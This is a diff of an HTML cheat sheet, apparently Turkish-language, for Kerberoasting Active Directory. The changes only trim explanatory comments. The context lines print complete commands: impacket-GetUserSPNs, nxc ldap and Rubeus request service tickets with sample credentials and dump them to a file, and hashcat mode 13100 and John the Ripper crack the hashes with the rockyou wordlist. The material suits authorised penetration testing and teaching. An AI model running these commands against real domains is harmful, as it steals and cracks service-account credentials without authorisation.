@@ -381,7 +381,7 @@
 
           <div class="cmd">
             <h3><span class="n">2</span>Ticket'ları al</h3>
-            <div class="code" data-lang="bash"><pre><code><span class="cm"># her SPN'li hesap için service ticket ister, hash'leri hashcat formatında dosyaya yazar</span>
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># ticket'ları dosyaya yazar</span>
 impacket-GetUserSPNs corp.local/jdoe:'Winter2025!' -dc-ip 10.0.0.10 -request -outputfile kerberoast_hashes.txt
 
 <span class="cm"># tek hesap</span>
@@ -393,8 +393,7 @@ nxc ldap 10.0.0.10 -u jdoe -p 'Winter2025!' --kerberoasting kerberoast_hashes.tx
 
           <div class="cmd">
             <h3><span class="n">3</span>Kır</h3>
-            <div class="code" data-lang="bash"><pre><code><span class="cm"># 13100: RC4 ile şifrelenmiş service ticket (Kerberoasting)</span>
-hashcat -m 13100 kerberoast_hashes.txt /usr/share/wordlists/rockyou.txt
+            <div class="code" data-lang="bash"><pre><code>hashcat -m 13100 kerberoast_hashes.txt /usr/share/wordlists/rockyou.txt
 
 <span class="cm"># John the Ripper</span>
 john --format=krb5tgs --wordlist=/usr/share/wordlists/rockyou.txt kerberoast_hashes.txt</code></pre></div>
@@ -404,13 +403,13 @@ john --format=krb5tgs --wordlist=/usr/share/wordlists/rockyou.txt kerberoast_has
         <div class="tab-panel" role="tabpanel" id="panel-windows" aria-labelledby="tab-windows" hidden>
           <div class="cmd">
             <h3><span class="n">1</span>SPN'li hesapları listele</h3>
-            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: SPN'li hesapları ve encryption type'larını listeler, ticket istemez</span>
+            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: SPN'li hesapları listeler</span>
 Rubeus.exe kerberoast /stats</code></pre></div>
           </div>
 
           <div class="cmd">
             <h3><span class="n">2</span>Ticket'ları al</h3>
-            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: bütün SPN'li hesaplar için ticket ister; /nowrap hash'i tek satırda yazar</span>
+            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: ticket'ları dosyaya yazar</span>
 Rubeus.exe kerberoast /outfile:kerberoast_hashes.txt /nowrap
 
 <span class="cm">:: tek hesap</span>
@@ -419,8 +418,7 @@ Rubeus.exe kerberoast /user:svc_sql /nowrap</code></pre></div>
 
           <div class="cmd">
             <h3><span class="n">3</span>Kır</h3>
-            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: 13100: RC4 ile şifrelenmiş service ticket (Kerberoasting)</span>
-hashcat.exe -m 13100 kerberoast_hashes.txt rockyou.txt
+            <div class="code" data-lang="cmd"><pre><code>hashcat.exe -m 13100 kerberoast_hashes.txt rockyou.txt
 
 <span class="cm">:: John the Ripper</span>
 john.exe --format=krb5tgs --wordlist=rockyou.txt kerberoast_hashes.txt</code></pre></div>
